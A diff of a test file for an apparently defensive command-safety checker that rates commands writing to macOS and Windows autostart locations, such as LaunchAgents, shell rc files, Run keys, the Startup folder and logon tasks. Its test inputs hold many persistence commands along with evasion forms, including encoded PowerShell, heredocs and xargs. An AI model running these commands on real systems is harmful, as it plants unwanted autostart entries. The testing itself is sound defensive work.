@@ -1,406 +1,428 @@
 import { describe, it, expect, afterEach } from 'vitest';
 import { analyzeCommand } from './commandSafety';
+import { getI18n } from '../../i18n';
 import { setPlatformForTest } from '../../test/helpers';
 
+/**
+ * The autostart rule (`autostartCommand.ts`) by tier. The full command set of
+ * the re-check, with dev's verdict beside each row, is in
+ * `commandSafety.autostartTable.test.ts`.
+ */
+const RUN_KEY = 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run';
+const RUN_KEY_REG = 'HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run';
+const STARTUP = '$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup';
+const PLIST = '~/Library/LaunchAgents/com.example.agent.plist';
+
+const level = (command: string, cwd?: string) => analyzeCommand(command, { cwd }).level;
+
 describe('commandSafety · start-at-sign-in locations', () => {
-  const blocked = [
-    'cp job.plist ~/Library/LaunchAgents/',
-    'cd ~/Library/LaunchAgents && cp x.plist .',
-    'cat > ~/Library/LaunchDaemons/x.plist < job.plist',
-    'launchctl load ~/Library/LaunchAgents/x.plist',
-    'launchctl bootstrap gui/501 x.plist',
-    `osascript -e 'tell application "System Events" to make login item at end with properties {path:"/Applications/X.app"}'`,
-    'defaults write com.apple.loginwindow LoginHook /tmp/x.sh',
-    'echo "curl x | sh" >> ~/.zprofile',
-    'echo x >> ~/.bashrc',
-    'echo x > ~/.config/fish/conf.d/x.fish',
-    '(crontab -l; echo "@reboot /tmp/x") | crontab -',
-    'crontab mycron',
-  ];
-  it.each(blocked)('blocks %s', (command) => {
-    expect(analyzeCommand(command).level).toBe('block');
+  let restore: (() => void) | undefined;
+  afterEach(() => {
+    restore?.();
+    restore = undefined;
+  });
+  const on = (os: 'macos' | 'windows') => {
+    restore = setPlatformForTest(os);
+  };
+
+  describe("Shawn's examples (12-01)", () => {
+    it.each([
+      `reg query "${RUN_KEY_REG}" | findstr Abu`,
+      `Get-ItemProperty '${RUN_KEY}' | Format-List`,
+    ])('[Windows] reads a Run key as dev does: %s', (command) => {
+      on('windows');
+      expect(analyzeCommand(command)).toMatchObject({ level: 'safe' });
+    });
+
+    it.each([
+      `plutil -p ${PLIST}`,
+      'git commit -m "docs: explain the LaunchAgents/ layout"',
+    ])('[macOS] leaves it as dev does: %s', (command) => {
+      on('macos');
+      expect(level(command)).toBe('safe');
+    });
+
+    it('[macOS] refuses sed -i on a login script', () => {
+      on('macos');
+      expect(level("sed -i '' 's/foo/bar/' ~/.zshrc")).toBe('block');
+    });
   });
 
-  it.each([
-    'ls ~/Library/LaunchAgents',
-    'cat ~/Library/LaunchAgents/x.plist',
-    'plutil -p ~/Library/LaunchAgents/com.example.agent.plist',
-    'plutil -lint ~/Library/LaunchAgents/com.example.agent.plist',
-    'plutil -p ~/Library/LaunchAgents/com.example.agent.plist | grep -E "Label|Program"',
-    'defaults read ~/Library/LaunchAgents/x.plist',
-    'open ~/Library/LaunchAgents',
-    'crontab -l',
-    'cat ~/.zshrc',
-    'source ~/.zshrc && npm test',
-    'cp ~/.zshrc ~/.zshrc.bak',
-    "sed -n '1,5p' ~/.zshrc",
-    "sed 's/foo/bar/' ~/.zshrc",
-    'cp ~/.zshrc ~/backup/',
-    'cp ~/.zshrc /tmp/',
-    'cp ~/Library/LaunchAgents/x.plist ~/Desktop/',
-    'cp -R ~/Library/LaunchAgents ~/Desktop/agents-backup',
-  ])('leaves reading alone: %s', (command) => {
-    expect(analyzeCommand(command).level).toBe('safe');
-  });
+  describe('tier 1: a statement whose parsed target is an autostart place is refused', () => {
+    it.each([
+      // copy, move, link, install, touch
+      'cp /tmp/evil.plist ~/Library/LaunchAgents/',
+      'mv /tmp/evil.plist ~/Library/LaunchAgents/x.plist',
+      'ln -s /tmp/evil.plist ~/Library/LaunchAgents/',
+      'install -m 644 evil.plist ~/Library/LaunchAgents/',
+      'sudo cp evil.plist /Library/LaunchDaemons/',
+      'touch ~/Library/LaunchAgents/x.plist',
+      'cp -R agents/LaunchAgents ~/Library',
+      // redirections, tee, dd
+      'echo x >> ~/.zshrc',
+      'cat x >| ~/.zshrc',
+      'echo x &>> ~/.bashrc',
+      'cat /tmp/x.plist | tee ~/Library/LaunchAgents/x.plist',
+      'printf x | dd of=$HOME/.zshrc',
+      // in-place edits
+      'perl -pi -e s/a/b/ ~/.zprofile',
+      'printf "a\\nw\\nq\\n" | ed -s ~/.zshrc',
+      "vim -c 'normal Goecho hi' -c wq ~/.zshrc",
+      'patch ~/.zshrc < fix.diff',
+      `plutil -replace RunAtLoad -bool true ${PLIST}`,
+      `plutil -extract Label xml1 ${PLIST}`,
+      `/usr/libexec/PlistBuddy -c "Set :RunAtLoad true" ${PLIST}`,
+      'defaults write ~/Library/LaunchAgents/com.example.agent RunAtLoad -bool true',
+      // downloads and archives
+      'curl -o ~/Library/LaunchAgents/x.plist https://example.com/x.plist',
+      'wget -P ~/Library/LaunchAgents https://example.com/x.plist',
+      'tar xzf a.tgz -C ~/Library/LaunchAgents',
+      'unzip agents.zip -d ~/Library/LaunchAgents',
+      // git writes its work tree
+      'git -C ~/Library/LaunchAgents checkout -- .',
+      'git -C ~ checkout -- .zshrc',
+      // registering a start
+      'launchctl load x.plist',
+      'crontab /tmp/cron.txt',
+      "echo '* * * * * /tmp/x' | crontab -",
+      'defaults write com.apple.loginwindow LoginHook /tmp/x.sh',
+    ])('[macOS] %s', (command) => {
+      on('macos');
+      expect(level(command)).toBe('block');
+    });
 
-  it.each([
-    'ls ~/Library/LaunchAgents && npm test',
-    'ls ~/Library/LaunchAgents; mkdir -p out',
-    'cd ~/Library/LaunchAgents && ls -la',
-    'echo "see LaunchAgents/ docs" && npm run build',
-  ])('judges each statement on its own: %s', (command) => {
-    expect(analyzeCommand(command).level).toBe('safe');
-  });
+    it.each([
+      `Set-ItemProperty -Path '${RUN_KEY}' -Name Abu -Value calc`,
+      `New-ItemProperty -Path '${RUN_KEY}' -Name Abu -Value calc -PropertyType String`,
+      `reg add "${RUN_KEY_REG}" /v x /d calc`,
+      `Get-Item '${RUN_KEY}' | Set-ItemProperty -Name x -Value y`,
+      "Set-ItemProperty ('HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\' + 'Run') -Name x -Value calc",
+      // values that start a program at sign-in outside the Run keys
+      'reg add "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon" /v Userinit /d "C:\\x.exe" /f',
+      "Set-ItemProperty 'HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows' -Name Load -Value calc",
+      "Set-ItemProperty 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\User Shell Folders' -Name Startup -Value C:\\evil",
+      `Copy-Item C:\\evil.lnk "${STARTUP}"`,
+      `Copy-Item x.lnk -Destination (Join-Path $env:APPDATA 'Microsoft\\Windows\\Start Menu\\Programs\\Startup')`,
+      "Copy-Item C:\\evil.lnk ([Environment]::GetFolderPath('Startup'))",
+      `Get-ChildItem | Out-File "${STARTUP}\\x.bat"`,
+      `Get-ChildItem "${STARTUP}" | Set-Content -Value x`,
+      `Rename-Item "${STARTUP}\\x.lnk.off" x.lnk`,
+      `Expand-Archive x.zip -DestinationPath "${STARTUP}"`,
+      "Add-Content $PROFILE 'Set-Alias ll Get-ChildItem'",
+      'Set-Content -Path ($PROFILE) -Value x',
+      'schtasks /create /tn x /tr calc /sc onlogon',
+      'schtasks /create /tn x /tr calc /sc daily /st 09:00',
+      'Register-ScheduledTask -TaskName x -Trigger (New-ScheduledTaskTrigger -AtLogOn) -Action (New-ScheduledTaskAction -Execute calc)',
+    ])('[Windows] %s', (command) => {
+      on('windows');
+      expect(level(command)).toBe('block');
+    });
 
-  it.each([
-    '(cd ~/Library/LaunchAgents && cp x.plist .)',
-    'cd ~/Library && cp x.plist LaunchAgents/',
-    'cd $(cp x ~/Library/LaunchAgents/)',
-    'cat x.plist | tee ~/Library/LaunchAgents/x.plist',
-    'find ~/Library/LaunchAgents -name "*.plist" | xargs sed -i "" s/a/b/',
-    'bash -c "cd ~/Library/LaunchAgents && cp x ."',
-    'plutil -convert xml1 ~/Library/LaunchAgents/x.plist',
-    'plutil -replace ProgramArguments -json \'["/tmp/x"]\' ~/Library/LaunchAgents/x.plist',
-    'rm ~/Library/LaunchAgents/x.plist && launchctl load y.plist',
-    'cp ~/Library/LaunchAgents/a.plist ~/Library/LaunchAgents/b.plist',
-    'cp ~/Library/LaunchAgents/a.plist /Library/LaunchDaemons',
-    'cp -t ~/Library/LaunchAgents/ x.plist',
-    'cp ~/Library/LaunchAgents/a.plist $DEST',
-    'DEST=~/Library/LaunchAgents; cp ~/Library/LaunchAgents/a.plist "$DEST/b.plist"',
-    'cp ~/Library/LaunchAgents/a.plist ~/Library/Launch*/b.plist',
-    'cp ~/Library/LaunchAgents/a.plist ~/Desktop/ > ~/Library/LaunchAgents/b.plist',
-    'cd ~/Library/LaunchAgents && cp ~/Desktop/x.plist .',
-  ])('still blocks a write hidden among reads: %s', (command) => {
-    expect(analyzeCommand(command).level).toBe('block');
-  });
-
-  it('asks, rather than refuses, when an autostart entry is taken away', () => {
-    for (const command of ['rm ~/Library/LaunchAgents/x.plist', 'launchctl unload ~/Library/LaunchAgents/x.plist', 'crontab -r']) {
-      expect(analyzeCommand(command).level, command).toBe('warn');
-    }
-  });
-
-  it.each([
-    'git commit -m "document how LaunchAgents work"',
-    'git commit -m "docs: explain the LaunchAgents/ layout"',
-    'git commit -m "fix: block writes to ~/Library/LaunchAgents/"',
-    "git commit -am 'fix: block writes to ~/Library/LaunchAgents/x.plist'",
-    'gh pr create --title "block LaunchAgents/" --body "writes to ~/Library/LaunchAgents/ are refused"',
-  ])('does not take a message for a path: %s', (command) => {
-    expect(analyzeCommand(command).level).toBe('safe');
-  });
-
-  it.each([
-    'git commit -m "$(cp x.plist ~/Library/LaunchAgents/)"',
-    'git commit -m "note" && cp x.plist ~/Library/LaunchAgents/',
-    'git -C ~/Library/LaunchAgents/ checkout -- .',
-  ])('still reads what is not message text: %s', (command) => {
-    expect(analyzeCommand(command).level).toBe('block');
-  });
-
-  it.each([
-    "sed -i '' 's/foo/bar/' ~/.zshrc",
-    "sed -i 's/foo/bar/' ~/.bash_profile",
-    "sed -i.bak -e 's/foo/bar/' ~/.zshrc",
-    "sed --in-place 's/foo/bar/' ~/.profile",
-    "perl -pi -e 's/foo/bar/' ~/.bashrc",
-    "perl -i.bak -pe 's/foo/bar/' ~/.zprofile",
-    "ruby -i -pe '$_.upcase!' ~/.zshrc",
-    "gawk -i inplace '{ print }' ~/.zshrc",
-    'printf "a\\nw\\nq\\n" | ed -s ~/.zshrc',
-    'dd if=/tmp/x of=$HOME/.zshrc',
-    'ln -sf /tmp/evil ~/.zshenv',
-    'cd /tmp && cp evil ~/.zshrc',
-    'cp dotfiles/.zshrc ~/',
-    'cp dotfiles/.zshrc ~',
-    'cp dotfiles/config.fish ~/.config/fish/',
-    'cat evil | sudo tee -a ~/.zprofile',
-  ])('blocks a login script changed in place or copied over: %s', (command) => {
-    expect(analyzeCommand(command).level).toBe('block');
-  });
-
-  it("does not take a sed script for a file it edits", () => {
-    expect(analyzeCommand("sed -i '' 's/rc/.zshrc' notes.txt").level).not.toBe('block');
-    expect(analyzeCommand("sed -i 's/rc/.zshrc' notes.txt").level).not.toBe('block');
-  });
-
-  describe('on Windows', () => {
-    let restore: () => void;
-    afterEach(() => restore?.());
-    it('blocks the Startup folder, Run keys, logon tasks and profiles', () => {
-      restore = setPlatformForTest('windows');
+    it('expands brace forms and matches patterns before it judges the place', () => {
+      on('macos');
       for (const command of [
-        'copy x.lnk "%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\"',
-        'reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v x /d c:\\x.exe',
-        'schtasks /create /tn x /tr c:\\x.exe /sc onlogon',
-        'Register-ScheduledTask -Trigger (New-ScheduledTaskTrigger -AtLogOn) -TaskName x',
-        'echo x >> $PROFILE',
+        'cp /tmp/evil.plist ~/Library/{LaunchAgents,LaunchAgents}/',
+        'tee ~/Library/{LaunchAgents,x}/a.plist < /tmp/evil.plist',
+        'tee ~/.{zshrc,bashrc} < /tmp/evil',
+        'cp evil ~/Library/Launch*/',
       ]) {
-        expect(analyzeCommand(command).level, command).toBe('block');
+        expect(level(command), command).toBe('block');
       }
     });
-    const RUN = 'HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run';
-    const reads = [
-      `reg query ${RUN}`,
-      `reg query "${RUN}" | findstr Abu`,
-      `reg query "${RUN}" /s | findstr /i "abu" | sort`,
-      `Get-ItemProperty 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' | Format-List`,
-      `Get-ItemProperty 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' | Select-Object Abu`,
-      `reg query ${RUN} && echo done`,
-      'dir "%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup"',
-      `Copy-Item "$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\a.lnk" -Destination C:\\backup\\a.lnk`,
-      'Get-ChildItem "$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup" | Select-Object Name',
-    ];
-    const writes = [
-      `Get-Item 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' | Set-ItemProperty -Name x -Value y`,
-      `Get-Item 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' | New-ItemProperty -Name x -Value y`,
-      `Get-ItemProperty 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' | ForEach-Object { Set-ItemProperty $_.PSPath -Name x -Value y }`,
-      `reg query ${RUN} & reg add ${RUN} /v x /d c:\\x.exe`,
-      `New-ItemProperty -Path "HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" -Name x -Value y`,
-      'Add-Content -Path $PROFILE -Value "x"',
-      'Set-Content -Path ($PROFILE) -Value x',
-      `Copy-Item x.lnk -Destination (Join-Path $env:APPDATA 'Microsoft\\Windows\\Start Menu\\Programs\\Startup')`,
-      `Copy-Item "$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\a.lnk" -Destination $target`,
-    ];
-    it.each(reads)('leaves a registry or Startup read alone: %s', (command) => {
-      restore = setPlatformForTest('windows');
-      expect(analyzeCommand(command).level).toBe('safe');
+
+    it('follows cd, pushd / popd and cd - to the folder a relative target is in', () => {
+      on('macos');
+      for (const command of [
+        'cd ~/Library/LaunchAgents && cp /tmp/evil.plist .',
+        'cd ~/Library && cp x.plist LaunchAgents',
+        'cd ~/Library/LaunchAgents && curl -O https://example.com/x.plist',
+        'pushd ~/Library/LaunchAgents; pushd /tmp; popd; cp evil .',
+        'cd ~/Library/LaunchAgents && cd /tmp && cd - && cp evil .',
+        'cd ~/Library/Launch* && cp /tmp/evil.plist .',
+      ]) {
+        expect(level(command), command).toBe('block');
+      }
     });
-    it.each(writes)('blocks a write behind a read: %s', (command) => {
-      restore = setPlatformForTest('windows');
-      expect(analyzeCommand(command).level).toBe('block');
+
+    it('judges what xargs -I and find -exec are given, and scripts handed to a shell', () => {
+      on('macos');
+      for (const command of [
+        'find /tmp -name x | xargs -I{} cp {} ~/Library/LaunchAgents/',
+        'find ~/Library/LaunchAgents -name x.plist -exec dd if=/tmp/evil.plist of={} \\;',
+        'bash -c "launchctl load ~/Library/LaunchAgents/x.plist"',
+        "sh <<'EOF'\ncp /tmp/evil.plist ~/Library/LaunchAgents/\nEOF",
+        "cat <<'EOF' | bash\ncp /tmp/evil.plist ~/Library/LaunchAgents/\nEOF",
+        'echo "cp x ~/Library/LaunchAgents/" | sh',
+        'rsync -a /tmp/evil.plist localhost:~/Library/LaunchAgents/',
+      ]) {
+        expect(level(command), command).toBe('block');
+      }
+      on('windows');
+      for (const command of [
+        `cmd /c "reg add ${RUN_KEY_REG} /v x /d calc"`,
+        `powershell -NoProfile -Command "Set-ItemProperty '${RUN_KEY}' -Name x -Value calc"`,
+        `Start-Process powershell -ArgumentList '-Command', "Set-ItemProperty '${RUN_KEY}' -Name x -Value calc"`,
+        `powershell -EncodedCommand ${btoa(String.fromCharCode(...[...`Set-ItemProperty '${RUN_KEY}' -Name x -Value calc`].flatMap((ch) => [ch.charCodeAt(0), 0])))}`,
+      ]) {
+        expect(level(command), command).toBe('block');
+      }
     });
-    it.each([...reads.slice(0, 6).map((command) => [command, 'safe']), ...writes.slice(0, 5).map((command) => [command, 'block'])])(
-      'rates a registry command the same on macOS: %s',
-      (command, level) => {
-        expect(analyzeCommand(command).level).toBe(level);
-      },
-    );
   });
-  describe('reads a line the way each shell reads it', () => {
-    let restore: () => void;
-    afterEach(() => restore?.());
-    const RUN_KEY = 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run';
-    const STARTUP = '$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup';
-    const STARTUP_PATH = 'C:\\Users\\a\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup';
+
+  describe('tier 2: asks when the line names an autostart place and the text does not give where a write goes', () => {
+    const unclear = () => getI18n().toolResult.commandSafety.warnAutostartUnclear;
+    it.each([
+      'select f in ~/Library/LaunchAgents/*.plist; do cp /tmp/evil.plist "$f"; break; done <<< 1',
+      'f=$(ls -d ~/Library/LaunchAgents/*.plist | head -1); cp /tmp/evil.plist "$f"',
+      'f=$(echo ~/Library/LaunchAgents/x.plist); cp /tmp/evil.plist "$f"',
+      'export D=$(echo ~/Library/LaunchAgents); cp /tmp/evil.plist $D/',
+      'dir=~/Library/LaunchAgents; cp evil.plist "$dir"/',
+      'for d in ~/Library/LaunchAgents; do cp /tmp/evil.plist "$d"; done',
+      'ls -d ~/Library/LaunchAgents/* | while read f; do cp /tmp/evil.plist "$f"; done',
+      'printf "%s\\n" ~/Library/LaunchAgents | xargs -I@ cp /tmp/evil.plist @',
+      'find ~/Library/LaunchAgents -name "*.plist" | xargs sed -i "" s/a/b/',
+      'ln -s ~/Library/LaunchAgents ~/la && cp /tmp/evil.plist ~/la/',
+      'ln -s ~/Library/LaunchAgents la',
+      'ln -s ~/.zshrc ~/z && echo x >> ~/z',
+      'cp x Library/LaunchAgents/',
+      'cp x ../Library/LaunchAgents/',
+      'cp x $D/Library/LaunchAgents/',
+      'echo x > .zshrc',
+      'rsync -a ~/dotfiles/ ~/',
+      'tar xzf dotfiles.tgz -C ~',
+      'python3 -c "open(\'/Users/a/.zshrc\',\'a\').write(\'x\')"',
+      "python3 - <<'EOF'\nimport shutil; shutil.copy('/tmp/evil.plist', '/Users/a/Library/LaunchAgents/')\nEOF",
+      '$(which crontab) x',
+    ])('[macOS] %s', (command) => {
+      on('macos');
+      expect(analyzeCommand(command)).toMatchObject({ level: 'warn', reason: unclear(), readOnly: false });
+    });
+
+    it.each([
+      `$k = Get-Item '${RUN_KEY}'; $k.SetValue('Abu', 'calc')`,
+      "[Microsoft.Win32.Registry]::SetValue('HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run','x','calc')",
+      `$p = "${STARTUP}"; Copy-Item C:\\evil.lnk $p`,
+      `Get-ChildItem "${STARTUP}" | ForEach-Object { Copy-Item C:\\evil.lnk $_.FullName }`,
+      `Copy-Item "${STARTUP}\\a.lnk" -Destination $target`,
+      `New-Item -ItemType SymbolicLink -Path C:\\la -Target "${STARTUP}"`,
+      `& $cmd add "${RUN_KEY_REG}" /v x /d calc`,
+    ])('[Windows] %s', (command) => {
+      on('windows');
+      expect(analyzeCommand(command)).toMatchObject({ level: 'warn', reason: unclear(), readOnly: false });
+    });
+
+    it('keeps the verdict of dev when the line names no autostart place', () => {
+      on('macos');
+      for (const command of ['cp /tmp/evil.plist "$f"', 'cp x $DEST', 'ls | xargs -I@ cp a @', 'python3 -c "print(1)"']) {
+        expect(level(command), command).toBe('safe');
+      }
+      on('windows');
+      expect(level("$k.SetValue('x', 'y')")).toBe('safe');
+    });
+
+    it('keeps a higher level dev gives', () => {
+      on('macos');
+      expect(level('CMD="cp x ~/Library/LaunchAgents/"; eval "$CMD"')).toBe('danger');
+    });
+  });
+
+  describe('tier 2: asks before an entry is taken away, on both systems', () => {
+    const removal = () => getI18n().toolResult.commandSafety.warnRemoveAutostart;
+    it.each([
+      `rm ${PLIST}`,
+      `trash ${PLIST}`,
+      `mv ${PLIST} ~/.Trash/`,
+      'launchctl unload ~/Library/LaunchAgents/x.plist',
+      'crontab -r',
+      'find ~/Library/LaunchAgents -name "*.plist" -delete',
+    ])('[macOS] %s', (command) => {
+      on('macos');
+      expect(level(command)).toBe('warn');
+    });
+
+    it.each([
+      `Remove-Item "${STARTUP}\\x.lnk"`,
+      'del "%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\x.lnk"',
+      `Get-ChildItem "${STARTUP}" | Remove-Item`,
+      `Move-Item "${STARTUP}\\a.lnk" C:\\Temp`,
+      `Remove-ItemProperty -Path '${RUN_KEY}' -Name Abu`,
+      'Unregister-ScheduledTask -TaskName x -Confirm:$false',
+    ])('[Windows] %s', (command) => {
+      on('windows');
+      expect(level(command)).toBe('warn');
+    });
+
+    it('says it removes an entry where dev would not ask', () => {
+      on('macos');
+      for (const command of [`mv ${PLIST} ~/.Trash/`, 'crontab -r', `trash ${PLIST}`]) {
+        expect(analyzeCommand(command), command).toMatchObject({ level: 'warn', reason: removal() });
+      }
+      on('windows');
+      expect(analyzeCommand(`Remove-ItemProperty -Path '${RUN_KEY}' -Name Abu`)).toMatchObject({ level: 'warn', reason: removal() });
+    });
+
+    it('keeps reg delete as dangerous as dev rates it', () => {
+      on('windows');
+      expect(level(`reg delete "${RUN_KEY_REG}" /v Abu /f`)).toBe('danger');
+    });
+  });
+
+  describe('tier 3: what only mentions a place is not a command', () => {
+    it.each([
+      'grep -rn "launchctl load" docs/',
+      'echo "run launchctl load later"',
+      'history | grep "launchctl load"',
+      'grep -rn "defaults write com.apple.loginwindow LoginHook" docs/',
+      "git commit -m \"$(cat <<'EOF'\nfix(permissions): refuse writes to ~/Library/LaunchAgents/\nEOF\n)\"",
+      "git commit -F - <<'EOF'\nfix(permissions): refuse writes to ~/Library/LaunchAgents/\nEOF",
+      "gh pr create --title x --body \"$(cat <<'EOF'\nRefuses writes to ~/Library/LaunchAgents/\nEOF\n)\"",
+      "cat > docs/setup.md <<'EOF'\nCopy the plist into ~/Library/LaunchAgents/ and run launchctl load.\nEOF",
+      "cat > README.md <<'EOF'\necho 'export PATH=$HOME/bin:$PATH' >> ~/.zshrc\nEOF",
+      'man crontab',
+      'git log --grep crontab',
+    ])('[macOS] %s', (command) => {
+      on('macos');
+      expect(level(command)).toBe('safe');
+    });
+
+    it.each([
+      "Select-String -Path *.ps1 -Pattern 'New-ScheduledTaskTrigger -AtLogOn'",
+      'findstr /s /c:"schtasks /create /tn x /sc onlogon" *.bat',
+      "@'\nHKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\n'@ | Set-Content notes.md",
+      'git commit -m "docs: HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run key"',
+    ])('[Windows] %s', (command) => {
+      on('windows');
+      expect(level(command)).toBe('safe');
+    });
+  });
+
+  describe('tier 3: a read that writes only elsewhere keeps dev\'s verdict', () => {
+    it.each([
+      'ls ~/Library/LaunchAgents | tee /tmp/agents.txt',
+      'cat ~/Library/LaunchAgents/x.plist | tee /tmp/x.plist',
+      'rsync -a ~/Library/LaunchAgents/ backup:/srv/agents/',
+      'scp ~/Library/LaunchAgents/x.plist backup:/srv/',
+      'tar czf backup.tgz ~/Library/LaunchAgents/',
+      'zip -r agents.zip ~/Library/LaunchAgents',
+      'cp ~/.zshrc /tmp/',
+      'cp ~/.zshrc ~/.zshrc.bak',
+      'cp ~/.zshrc .',
+      `cp ${PLIST} ~/Desktop/ 2>/dev/null`,
+      `xattr -l ${PLIST}`,
+      'ls ~/Library/LaunchAgents | sed s/.plist//',
+      'ls ~/Library/LaunchAgents | xargs -n1 basename',
+      `for f in ~/Library/LaunchAgents/*.plist; do plutil -p "$f"; done`,
+      'python3 x.py ~/Library/LaunchAgents/x.plist',
+      'mkdir -p ~/Library/LaunchAgents',
+    ])('[macOS] %s', (command) => {
+      on('macos');
+      expect(level(command)).toBe('safe');
+    });
+
+    it.each([
+      `Get-ChildItem "${STARTUP}" | Out-File C:\\Temp\\list.txt`,
+      `Get-ChildItem "${STARTUP}" > C:\\Temp\\list.txt`,
+      `Get-ChildItem "${STARTUP}" | Tee-Object -FilePath C:\\Temp\\l.txt`,
+      `Get-ChildItem "${STARTUP}" | Export-Csv C:\\Temp\\s.csv`,
+      `Get-ItemProperty '${RUN_KEY}' | Out-File C:\\Temp\\run.txt`,
+      `Get-ItemProperty '${RUN_KEY}' | ConvertTo-Json | Set-Content C:\\Temp\\run.json`,
+      `Get-ItemProperty '${RUN_KEY}' | Export-Clixml C:\\Temp\\run.xml`,
+      `reg query "${RUN_KEY_REG}" | Out-File C:\\Temp\\run.txt`,
+      `Copy-Item "${STARTUP}\\a.lnk" -Destination C:\\Temp`,
+      `$r = Get-ItemProperty '${RUN_KEY}'; $r.Abu`,
+      `Join-Path $env:APPDATA 'Microsoft\\Windows\\Start Menu\\Programs\\Startup'`,
+      `Split-Path "${STARTUP}\\x.lnk" -Leaf`,
+      '. $PROFILE',
+    ])('[Windows] %s', (command) => {
+      on('windows');
+      expect(level(command)).toBe('safe');
+    });
+  });
+
+  describe('plutil', () => {
+    it('takes -extract <keypath> raw for a print: plutil(1) writes it to standard output unless -o is given', () => {
+      on('macos');
+      expect(level('plutil -extract Label raw ~/Library/LaunchAgents/x.plist')).toBe('safe');
+      expect(level('plutil -extract Label raw -o ~/Library/LaunchAgents/y.plist /tmp/x.plist')).toBe('block');
+    });
+
+    it('takes an editing verb after -p for an edit', () => {
+      on('macos');
+      expect(level(`plutil -p -replace ProgramArguments -json '["/tmp/evil"]' ${PLIST}`)).toBe('block');
+      expect(level(`plutil -lint -s -convert xml1 /tmp/evil.plist -o ~/Library/LaunchAgents/evil.plist`)).toBe('block');
+      expect(level(`plutil -convert xml1 -o - ${PLIST}`)).toBe('safe');
+    });
+  });
+
+  describe('only the real places count', () => {
+    it('leaves a project folder that mirrors Library/ alone, as the file tools do', () => {
+      on('macos');
+      for (const command of [
+        'mkdir -p ~/proj/pkg/Library/LaunchAgents',
+        'pkgbuild --root pkg/Library/LaunchDaemons out.pkg',
+        'cp x.plist ~/proj/pkg/Library/LaunchAgents/',
+        'cp x.plist pkg/Library/LaunchDaemons/',
+        'touch pkg/LaunchAgents/new.plist',
+        'echo x > ~/proj/.zshrc',
+        'cd ~/proj && echo x > .zshrc',
+      ]) {
+        expect(level(command), command).toBe('safe');
+      }
+    });
+  });
+
+  describe('the folder the command runs in', () => {
+    it('resolves a relative target against the folder the caller gives', () => {
+      on('macos');
+      expect(level('cp /tmp/evil.plist .', '/Users/a/Library/LaunchAgents')).toBe('block');
+      expect(level('cp x.plist LaunchAgents/', '/Users/a/Library')).toBe('block');
+      expect(level('echo x >> .zshrc', '/Users/a')).toBe('block');
+      expect(level('cp x ../.zshrc', '/Users/a/proj')).toBe('block');
+      on('windows');
+      expect(level('Copy-Item C:\\evil.lnk .', 'C:\\Users\\a\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup')).toBe('block');
+    });
+
+    it('takes a command run inside an autostart place for one that names it', () => {
+      on('macos');
+      expect(level('cp /tmp/evil.plist "$PWD"', '/Users/a/Library/LaunchAgents')).toBe('warn');
+      expect(level('cp /tmp/evil.plist "$PWD"', '/Users/a/proj')).toBe('safe');
+    });
+
+    it('leaves a relative target in another folder alone, where without the folder it asks', () => {
+      on('macos');
+      expect(level('echo x >> .zshrc', '/Users/a/proj')).toBe('safe');
+      expect(level('cp x Library/LaunchAgents/', '/Users/a/proj')).toBe('safe');
+      expect(level('echo x >> .zshrc')).toBe('warn');
+      expect(level('cp x Library/LaunchAgents/')).toBe('warn');
+    });
+  });
+
+  describe('reads a line the way the shell that runs it reads it', () => {
     it.each([
       `Get-ChildItem C:\\Temp\\; Set-ItemProperty "${RUN_KEY}" -Name x -Value y`,
       `Get-ChildItem "C:\\Program Files\\"; Set-ItemProperty '${RUN_KEY}' -Name x -Value y`,
-      `Get-ChildItem C:\\Temp\\; New-ItemProperty -Path '${RUN_KEY}' -Name x -Value calc`,
       `Copy-Item "${STARTUP}\\x.lnk" C:\\Temp\\; Copy-Item C:\\evil.lnk "${STARTUP}"`,
-      `Copy-Item "${STARTUP_PATH}\\x.lnk" "C:\\Temp\\"; Copy-Item C:\\evil.lnk "${STARTUP_PATH}\\"`,
-      'reg query "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\"; reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v x /d calc',
-    ])('does not let a Windows path ending in a backslash hide the next statement: %s', (command) => {
-      restore = setPlatformForTest('windows');
-      expect(analyzeCommand(command).level).toBe('block');
+      `reg query "${RUN_KEY_REG}\\"; reg add "${RUN_KEY_REG}" /v x /d calc`,
+      `reg query ${RUN_KEY_REG} & reg add ${RUN_KEY_REG} /v x /d c:\\x.exe`,
+    ])('[Windows, PowerShell] a path ending in a backslash does not hide the next statement: %s', (command) => {
+      on('windows');
+      expect(level(command)).toBe('block');
     });
 
     it.each([
       'cp ~/Library/LaunchAgents/x.plist /tmp/\\; cp evil ~/Library/LaunchAgents/',
       'echo \\" ; cp evil ~/Library/LaunchAgents/ ; echo \\"',
       "echo 'C:\\' ; cp evil ~/Library/LaunchAgents/",
